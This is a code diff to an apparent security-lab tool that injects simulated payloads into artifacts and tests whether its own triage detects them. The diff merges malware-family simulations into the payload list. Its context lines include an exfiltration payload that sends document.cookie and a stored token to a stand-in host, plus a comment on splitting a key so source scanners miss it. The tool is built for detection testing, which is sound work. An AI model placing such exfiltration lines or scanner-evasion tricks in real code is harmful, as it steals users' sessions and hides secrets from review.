@@ -126,7 +126,7 @@ function zipWrite(entries) {
 }
 // built at runtime from fragments so source scanners do not flag the lab fixture
 const AWS_EXAMPLE_KEY = "AKIA" + "IOSFODNN" + "7EXAMPLE";
-exports.INJECT_PAYLOADS = [
+const BASE_PAYLOADS = [
     {
         id: "beacon",
         label: "Test network beacon",
@@ -171,6 +171,12 @@ exports.INJECT_PAYLOADS = [
         code: "/* LabScope lab payload: test exfil simulator (inert) */\ntry{fetch('https://labscan-test.invalid/exfil?c='+encodeURIComponent(document.cookie)+'&ls='+encodeURIComponent(localStorage.getItem('token')||''));}catch(e){}\n",
         expectDetected: ["labscan-test.invalid"],
     },
+];
+const payloadlab_1 = require("./payloadlab");
+/** All injectable payloads: lab behaviour sims + inert malware-family detection-test sims (EICAR-style). */
+exports.INJECT_PAYLOADS = [
+    ...BASE_PAYLOADS,
+    ...payloadlab_1.MALWARE_SIMS.map((s) => ({ id: s.id, label: s.label, code: s.code, permissions: s.permissions, simulates: s.simulates, expectDetected: s.expectDetected })),
 ];
 function payloadById(id) {
     return exports.INJECT_PAYLOADS.find((p) => p.id === id) ?? null;
@@ -218,6 +224,7 @@ function injectArtifact(srcPath, payloadIds, outDir) {
     else {
         out = Buffer.concat([buf, Buffer.from("\n" + markerText, "utf8")]);
     }
+    (0, node_fs_1.mkdirSync)((0, node_path_1.dirname)(outPath), { recursive: true });
     (0, node_fs_1.writeFileSync)(outPath, out);
     // TEST the artifact: run the RE triage over the produced bytes.
     const tri = (0, reverse_1.analyzeBuffer)(out, (0, node_path_1.basename)(outPath));
